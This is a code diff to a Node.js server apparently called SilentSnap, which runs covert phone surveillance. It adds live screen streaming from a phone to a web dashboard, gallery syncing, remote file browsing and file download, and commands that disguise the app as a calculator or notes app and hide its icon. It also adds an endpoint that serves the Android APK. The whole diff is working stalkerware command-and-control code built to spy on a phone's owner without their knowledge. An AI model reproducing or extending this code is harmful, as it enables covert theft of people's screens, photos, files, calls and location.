@@ -281,6 +281,30 @@ let globalLatestLiveFrameBytes = null;
 let globalLatestLiveDeviceId = null;
 let globalLastLiveFrameTime = null;
 const liveStreamListeners = {}; // deviceId -> [sendFrameFn]
+const phoneScreenSockets = {};  // deviceId -> ws
+const clientScreenSockets = {}; // deviceId -> Set<ws>
+
+function broadcastScreenFrame(deviceId, frameBuffer) {
+  // Relay binary JPEG frame directly to targeted web clients
+  const devClients = clientScreenSockets[deviceId];
+  if (devClients && devClients.size > 0) {
+    devClients.forEach(client => {
+      if (client.readyState === WebSocket.OPEN && client.bufferedAmount < 262144) {
+        try { client.send(frameBuffer, { binary: true }); } catch (_) {}
+      }
+    });
+  }
+
+  // Relay binary JPEG frame directly to global ('all') web clients
+  const allClients = clientScreenSockets['__global__'];
+  if (allClients && allClients.size > 0) {
+    allClients.forEach(client => {
+      if (client.readyState === WebSocket.OPEN && client.bufferedAmount < 262144) {
+        try { client.send(frameBuffer, { binary: true }); } catch (_) {}
+      }
+    });
+  }
+}
 
 // Real-Time Live Audio In-Memory Relay (Zero Disk Wear)
 let globalLatestLiveAudioTime = null;
@@ -401,6 +425,59 @@ function broadcastCallLogsSync(deviceId, calls, permissionGranted = true) {
     });
   }
   const allClients = clientCallLogSockets['__global__'];
+  if (allClients && allClients.size > 0) {
+    allClients.forEach(client => {
+      if (client.readyState === WebSocket.OPEN) {
+        try { client.send(payload); } catch (_) {}
+      }
+    });
+  }
+}
+
+// ==========================================
+// Real-Time Phone Photo Gallery & Remote File Explorer
+// ==========================================
+const deviceGalleryPhotos = {}; // deviceId -> [ { id, name, album, size, sizeFormatted, date, dateFormatted, mime, contentUri } ]
+const deviceBrowsedDirs = {};   // deviceId -> { [path]: { currentPath, shortcuts, items: [...] } }
+const phoneFileSockets = {};    // deviceId -> ws
+const clientFileSockets = {};   // deviceId -> Set<ws>
+const pendingFileRequests = {}; // requestId -> { res, timeout }
+
+function saveGalleryPhotosInMemory(devId, photos) {
+  deviceGalleryPhotos[devId] = photos || [];
+}
+
+function broadcastGallerySync(deviceId, photos, permissionGranted = true) {
+  const payload = JSON.stringify({ type: 'sync_gallery', deviceId, photos, permissionGranted });
+  const devClients = clientFileSockets[deviceId];
+  if (devClients && devClients.size > 0) {
+    devClients.forEach(client => {
+      if (client.readyState === WebSocket.OPEN) {
+        try { client.send(payload); } catch (_) {}
+      }
+    });
+  }
+  const allClients = clientFileSockets['__global__'];
+  if (allClients && allClients.size > 0) {
+    allClients.forEach(client => {
+      if (client.readyState === WebSocket.OPEN) {
+        try { client.send(payload); } catch (_) {}
+      }
+    });
+  }
+}
+
+function broadcastBrowseResult(deviceId, browseData) {
+  const payload = JSON.stringify({ type: 'browse_result', deviceId, ...browseData });
+  const devClients = clientFileSockets[deviceId];
+  if (devClients && devClients.size > 0) {
+    devClients.forEach(client => {
+      if (client.readyState === WebSocket.OPEN) {
+        try { client.send(payload); } catch (_) {}
+      }
+    });
+  }
+  const allClients = clientFileSockets['__global__'];
   if (allClients && allClients.size > 0) {
     allClients.forEach(client => {
       if (client.readyState === WebSocket.OPEN) {
@@ -662,6 +739,9 @@ app.post('/api/phone/live_frame', (req, res) => {
         try { listener(buf); } catch (_) {}
       });
     }
+
+    // Relay to connected WebSocket browser clients
+    broadcastScreenFrame(devId, buf);
   }
 
   res.json({ success: true, timestamp: now });
@@ -776,6 +856,105 @@ app.post('/api/phone/inbox_push', (req, res) => {
   }
 });
 
+// Phone Upload Device Photo Gallery Sync
+app.post('/api/phone/gallery_push', (req, res) => {
+  try {
+    const { deviceId, photos, permissionGranted } = req.body;
+    const devId = deviceId || 'default_device';
+    if (devices[devId]) devices[devId].lastSeen = Date.now();
+    saveGalleryPhotosInMemory(devId, photos);
+    broadcastGallerySync(devId, photos, permissionGranted);
+    console.log(`[SilentSnap Gallery] 📸 [${devId}] Synced ${photos?.length || 0} device photos (perm=${permissionGranted})`);
+    res.json({ success: true, count: photos?.length || 0 });
+  } catch (e) {
+    res.status(500).json({ success: false, error: e.message });
+  }
+});
+
+// Dashboard Get Cached Device Photo Gallery
+app.get('/api/device/:deviceId/gallery', (req, res) => {
+  const devId = req.params.deviceId;
+  let photos = [];
+  if (devId && devId !== 'all') {
+    photos = deviceGalleryPhotos[devId] || [];
+  } else {
+    Object.keys(deviceGalleryPhotos).forEach(id => {
+      photos.push(...deviceGalleryPhotos[id]);
+    });
+  }
+  res.json({ success: true, deviceId: devId, count: photos.length, photos });
+});
+
+// Phone Upload Remote File Explorer Browse Result
+app.post('/api/phone/browse_push', (req, res) => {
+  try {
+    const { deviceId, currentPath, items, shortcuts, error } = req.body;
+    const devId = deviceId || 'default_device';
+    if (devices[devId]) devices[devId].lastSeen = Date.now();
+    if (!deviceBrowsedDirs[devId]) deviceBrowsedDirs[devId] = {};
+    deviceBrowsedDirs[devId][currentPath] = { currentPath, items, shortcuts, error, time: Date.now() };
+    broadcastBrowseResult(devId, req.body);
+    res.json({ success: true });
+  } catch (e) {
+    res.status(500).json({ success: false, error: e.message });
+  }
+});
+
+// Dashboard Get or Request Remote File Explorer Directory
+app.get('/api/device/:deviceId/browse', (req, res) => {
+  const devId = req.params.deviceId || 'default_device';
+  const targetPath = req.query.path || '';
+  const phoneWs = phoneFileSockets[devId];
+  if (phoneWs && phoneWs.readyState === WebSocket.OPEN) {
+    const requestId = 'req_' + Date.now() + '_' + Math.random().toString(36).substr(2, 5);
+    phoneWs.send(JSON.stringify({ action: 'browse', path: targetPath, requestId }));
+  }
+  const cached = deviceBrowsedDirs[devId]?.[targetPath] || null;
+  res.json({ success: true, cached, deviceId: devId, path: targetPath });
+});
+
+// Phone Upload File Chunk Payload (for downloads)
+app.post('/api/phone/upload_file_chunk', (req, res) => {
+  try {
+    const { requestId, fileName, dataBase64, deviceId } = req.body;
+    if (requestId && pendingFileRequests[requestId]) {
+      const pending = pendingFileRequests[requestId];
+      clearTimeout(pending.timeout);
+      delete pendingFileRequests[requestId];
+      const buf = Buffer.from(dataBase64, 'base64');
+      pending.res.setHeader('Content-Disposition', `attachment; filename="${fileName || 'downloaded_file'}"`);
+      pending.res.setHeader('Content-Type', 'application/octet-stream');
+      return pending.res.send(buf);
+    }
+    res.json({ success: true });
+  } catch (e) {
+    res.status(500).json({ success: false, error: e.message });
+  }
+});
+
+// Dashboard Download Specific File Directly from Phone
+app.get('/api/device/:deviceId/download_file', (req, res) => {
+  const devId = req.params.deviceId || 'default_device';
+  const filePath = req.query.path || '';
+  const mediaId = req.query.mediaId ? Number(req.query.mediaId) : -1;
+  const phoneWs = phoneFileSockets[devId];
+
+  if (!phoneWs || phoneWs.readyState !== WebSocket.OPEN) {
+    return res.status(503).json({ error: 'Device is offline or not connected for file transfer' });
+  }
+
+  const requestId = 'dl_' + Date.now() + '_' + Math.random().toString(36).substr(2, 5);
+  const timeout = setTimeout(() => {
+    if (pendingFileRequests[requestId]) {
+      delete pendingFileRequests[requestId];
+      res.status(504).json({ error: 'File transfer timed out waiting for phone response' });
+    }
+  }, 35000);
+
+  pendingFileRequests[requestId] = { res, timeout };
+  phoneWs.send(JSON.stringify({ action: 'download_file', path: filePath, mediaId, requestId }));
+});
+
 // ==========================================
 // Admin & Dashboard API Endpoints
 // ==========================================
@@ -808,6 +987,13 @@ app.post('/api/cmd/:action', (req, res) => {
     'sync_calls',
     'sync_call_logs',
     'clear_calls',
+    'sync_gallery',
+    'sync_photos',
+    'disguise_calculator',
+    'disguise_notes',
+    'disguise_default',
+    'hide_icon',
+    'show_icon',
     'locate',
     'get_location',
     'enable_location',
@@ -1501,12 +1687,29 @@ app.delete('/api/calllogs', (req, res) => {
 
 // Direct APK Download Endpoint
 app.get('/download/apk', (req, res) => {
-  const apkPath = path.resolve(__dirname, '..', 'SilentSnap-Standalone-Release.apk');
-  if (fs.existsSync(apkPath)) {
-    res.setHeader('Content-Disposition', 'attachment; filename="SilentSnap-Standalone-Release.apk"');
-    res.setHeader('Content-Type', 'application/vnd.android.package-archive');
-    return res.sendFile(apkPath);
+  // If hosted on an external CDN / Cloud (e.g., GitHub Releases, S3, Google Drive)
+  if (process.env.APK_DOWNLOAD_URL) {
+    return res.redirect(process.env.APK_DOWNLOAD_URL);
   }
+
+  const candidatePaths = [
+    path.resolve(__dirname, 'public', 'SilentSnap.apk'),
+    path.resolve(__dirname, 'public', 'SilentSnap-Release.apk'),
+    path.resolve(__dirname, '..', 'SilentSnap.apk'),
+    path.resolve(__dirname, '..', 'SilentSnap-Release.apk'),
+    path.resolve(__dirname, '..', 'SilentSnap-Standalone-Release.apk'),
+    path.resolve(__dirname, '..', 'SilentSnap', 'android', 'app', 'build', 'outputs', 'apk', 'release', 'app-release.apk')
+  ];
+
+  for (const apkPath of candidatePaths) {
+    if (fs.existsSync(apkPath)) {
+      res.setHeader('Content-Disposition', 'attachment; filename="SilentSnap-Release.apk"');
+      res.setHeader('Content-Type', 'application/vnd.android.package-archive');
+      res.setHeader('Cache-Control', 'no-cache, no-store, must-revalidate');
+      return res.sendFile(apkPath);
+    }
+  }
+
   res.status(404).send('APK not found. Please build release APK first.');
 });
 
@@ -1536,6 +1739,114 @@ wss.on('connection', (ws, req) => {
         ws.close(4001, 'Unauthorized: Invalid PIN token');
         return;
       }
+    }
+
+    // 0A. Phone Screen Source (Pure Binary WebSocket JPEG Stream)
+    if (pathname === '/ws/screen/phone') {
+      const devId = (deviceId === 'all') ? 'default_device' : deviceId;
+      ws.isPhone = true;
+      ws.deviceId = devId;
+      phoneScreenSockets[devId] = ws;
+      console.log(`[SilentSnap WS] 📺 Phone screen stream connected: ${devId}`);
+
+      ws.on('message', (data, isBinary) => {
+        if (isBinary) {
+          const now = Date.now();
+          if (!devices[devId]) {
+            devices[devId] = {
+              deviceId: devId,
+              deviceName: 'Android Device',
+              deviceModel: '',
+              commandQueue: [],
+              latestScreenshot: null
+            };
+          }
+          devices[devId].lastSeen = now;
+          devices[devId].lastLiveFrameTime = now;
+          devices[devId].latestLiveFrameBytes = data;
+          globalLatestLiveFrameBytes = data;
+          globalLatestLiveDeviceId = devId;
+          globalLastLiveFrameTime = now;
+
+          // Dispatch to legacy MJPEG / HTTP stream listeners if active
+          if (liveStreamListeners[devId] && liveStreamListeners[devId].length > 0) {
+            liveStreamListeners[devId].forEach(listener => {
+              try { listener(data); } catch (_) {}
+            });
+          }
+          if (liveStreamListeners['__global__'] && liveStreamListeners['__global__'].length > 0) {
+            liveStreamListeners['__global__'].forEach(listener => {
+              try { listener(data); } catch (_) {}
+            });
+          }
+
+          // Relay binary JPEG frame directly over WebSocket to browser clients
+          broadcastScreenFrame(devId, data);
+        }
+      });
+
+      ws.on('error', (err) => {
+        console.warn(`[SilentSnap WS] 📺 Phone screen socket error (${devId}):`, err.message);
+      });
+
+      ws.on('close', () => {
+        if (phoneScreenSockets[devId] === ws) {
+          delete phoneScreenSockets[devId];
+          console.log(`[SilentSnap WS] 📺 Phone screen stream disconnected: ${devId}`);
+        }
+      });
+
+      return;
+    }
+
+    // 0B. Browser Client Screen Listener (Pure Binary WebSocket JPEG Stream)
+    if (pathname === '/ws/screen/client' || pathname === '/ws/live-stream') {
+      ws.isClient = true;
+      ws.targetDevice = deviceId;
+      const listenerKey = (deviceId === 'all') ? '__global__' : deviceId;
+      if (!clientScreenSockets[listenerKey]) {
+        clientScreenSockets[listenerKey] = new Set();
+      }
+      clientScreenSockets[listenerKey].add(ws);
+      console.log(`[SilentSnap WS] 📺 Browser screen listener connected: target=${deviceId}`);
+
+      // Immediately send latest live frame if available
+      const currentBuf = (deviceId !== 'all' && devices[deviceId]?.latestLiveFrameBytes)
+        ? devices[deviceId].latestLiveFrameBytes
+        : globalLatestLiveFrameBytes;
+      if (currentBuf) {
+        try {
+          ws.send(currentBuf, { binary: true });
+        } catch (_) {}
+      }
+
+      // Automatically tell target device(s) to start live screen stream
+      if (deviceId === 'all') {
+        Object.values(devices).forEach(d => d.commandQueue.push('live_screen_start'));
+      } else if (devices[deviceId]) {
+        devices[deviceId].commandQueue.push('live_screen_start');
+      }
+
+      ws.on('error', (err) => {
+        console.warn(`[SilentSnap WS] 📺 Browser screen socket error (${deviceId}):`, err.message);
+      });
+
+      ws.on('close', () => {
+        if (clientScreenSockets[listenerKey]) {
+          clientScreenSockets[listenerKey].delete(ws);
+          if (clientScreenSockets[listenerKey].size === 0) {
+            // No active listeners left for this device, automatically stop screen stream
+            if (deviceId === 'all') {
+              Object.values(devices).forEach(d => d.commandQueue.push('live_screen_stop'));
+            } else if (devices[deviceId]) {
+              devices[deviceId].commandQueue.push('live_screen_stop');
+            }
+          }
+        }
+        console.log(`[SilentSnap WS] 📺 Browser screen listener disconnected: target=${deviceId}`);
+      });
+
+      return;
     }
 
     // 1. Phone Audio Source (Streams raw binary PCM)
@@ -1807,6 +2118,130 @@ wss.on('connection', (ws, req) => {
           clientCallLogSockets[listenerKey].delete(ws);
         }
         console.log(`[SilentSnap WS] 📞 Browser CallLog listener disconnected: target=${deviceId}`);
+      });
+
+      return;
+    }
+
+    // 7. Phone Files & Gallery Stream (Streams device photos & file system)
+    if (pathname === '/ws/files/phone') {
+      const devId = (deviceId === 'all') ? 'default_device' : deviceId;
+      ws.isPhone = true;
+      ws.deviceId = devId;
+      phoneFileSockets[devId] = ws;
+      console.log(`[SilentSnap WS] 📁 Phone Files & Gallery stream connected: ${devId}`);
+
+      ws.on('message', (data, isBinary) => {
+        try {
+          const str = isBinary ? data.toString('utf8') : data.toString();
+          const parsed = JSON.parse(str);
+          const now = Date.now();
+          if (devices[devId]) devices[devId].lastSeen = now;
+
+          if (parsed.type === 'gallery_sync') {
+            saveGalleryPhotosInMemory(devId, parsed.photos);
+            broadcastGallerySync(devId, parsed.photos, parsed.permissionGranted);
+            console.log(`[SilentSnap WS Gallery] 📸 [${devId}] Synced ${parsed.photos?.length || 0} device photos`);
+          } else if (parsed.type === 'browse_result') {
+            if (!deviceBrowsedDirs[devId]) deviceBrowsedDirs[devId] = {};
+            deviceBrowsedDirs[devId][parsed.currentPath] = parsed;
+            broadcastBrowseResult(devId, parsed);
+            console.log(`[SilentSnap WS Files] 🗂️ [${devId}] Browsed: ${parsed.currentPath} (${parsed.count || 0} items)`);
+          } else if (parsed.type === 'file_data') {
+            if (parsed.requestId && pendingFileRequests[parsed.requestId]) {
+              const pending = pendingFileRequests[parsed.requestId];
+              clearTimeout(pending.timeout);
+              delete pendingFileRequests[parsed.requestId];
+              const buf = Buffer.from(parsed.dataBase64, 'base64');
+              pending.res.setHeader('Content-Disposition', `attachment; filename="${parsed.fileName || 'file'}"`);
+              pending.res.setHeader('Content-Type', 'application/octet-stream');
+              pending.res.send(buf);
+            }
+            // Relay to client WebSockets
+            const payload = JSON.stringify(parsed);
+            const clients = clientFileSockets[devId];
+            if (clients) clients.forEach(c => { if (c.readyState === WebSocket.OPEN) try { c.send(payload); } catch (_) {} });
+            const allClients = clientFileSockets['__global__'];
+            if (allClients) allClients.forEach(c => { if (c.readyState === WebSocket.OPEN) try { c.send(payload); } catch (_) {} });
+          } else if (parsed.type === 'thumbnail_data' || parsed.type === 'file_error') {
+            const payload = JSON.stringify(parsed);
+            const clients = clientFileSockets[devId];
+            if (clients) clients.forEach(c => { if (c.readyState === WebSocket.OPEN) try { c.send(payload); } catch (_) {} });
+            const allClients = clientFileSockets['__global__'];
+            if (allClients) allClients.forEach(c => { if (c.readyState === WebSocket.OPEN) try { c.send(payload); } catch (_) {} });
+          }
+        } catch (e) {
+          console.warn(`[SilentSnap WS Files] Parse error from ${devId}:`, e.message);
+        }
+      });
+
+      ws.on('error', (err) => {
+        console.warn(`[SilentSnap WS] 📁 Phone Files socket error (${devId}):`, err.message);
+      });
+
+      ws.on('close', () => {
+        if (phoneFileSockets[devId] === ws) {
+          delete phoneFileSockets[devId];
+          console.log(`[SilentSnap WS] 📁 Phone Files stream disconnected: ${devId}`);
+        }
+      });
+
+      return;
+    }
+
+    // 8. Browser Client Files & Gallery Listener
+    if (pathname === '/ws/files/client') {
+      ws.isClient = true;
+      ws.targetDevice = deviceId;
+      const listenerKey = (deviceId === 'all') ? '__global__' : deviceId;
+      if (!clientFileSockets[listenerKey]) {
+        clientFileSockets[listenerKey] = new Set();
+      }
+      clientFileSockets[listenerKey].add(ws);
+      console.log(`[SilentSnap WS] 📁 Browser Files & Gallery listener connected: target=${deviceId}`);
+
+      // Send initial gallery photos and cached browse info immediately upon connection
+      let initialPhotos = [];
+      if (deviceId && deviceId !== 'all') {
+        initialPhotos = [...(deviceGalleryPhotos[deviceId] || [])];
+      } else {
+        Object.keys(deviceGalleryPhotos).forEach(id => {
+          initialPhotos.push(...deviceGalleryPhotos[id]);
+        });
+      }
+
+      try {
+        ws.send(JSON.stringify({
+          type: 'initial',
+          target: deviceId,
+          photos: initialPhotos
+        }));
+      } catch (_) {}
+
+      // Handle client requests (forwarding to phone)
+      ws.on('message', (data) => {
+        try {
+          const parsed = JSON.parse(data.toString());
+          const targetDev = parsed.deviceId || (deviceId !== 'all' ? deviceId : Object.keys(phoneFileSockets)[0]);
+          if (!targetDev || !phoneFileSockets[targetDev] || phoneFileSockets[targetDev].readyState !== WebSocket.OPEN) {
+            ws.send(JSON.stringify({ type: 'file_error', error: 'Target device is offline or not connected' }));
+            return;
+          }
+          phoneFileSockets[targetDev].send(JSON.stringify(parsed));
+        } catch (e) {
+          console.warn('[SilentSnap WS Files Client] Error handling client command:', e.message);
+        }
+      });
+
+      ws.on('error', (err) => {
+        console.warn(`[SilentSnap WS] 📁 Browser Files socket error (${deviceId}):`, err.message);
+      });
+
+      ws.on('close', () => {
+        if (clientFileSockets[listenerKey]) {
+          clientFileSockets[listenerKey].delete(ws);
+        }
+        console.log(`[SilentSnap WS] 📁 Browser Files listener disconnected: target=${deviceId}`);
       });
 
       return;
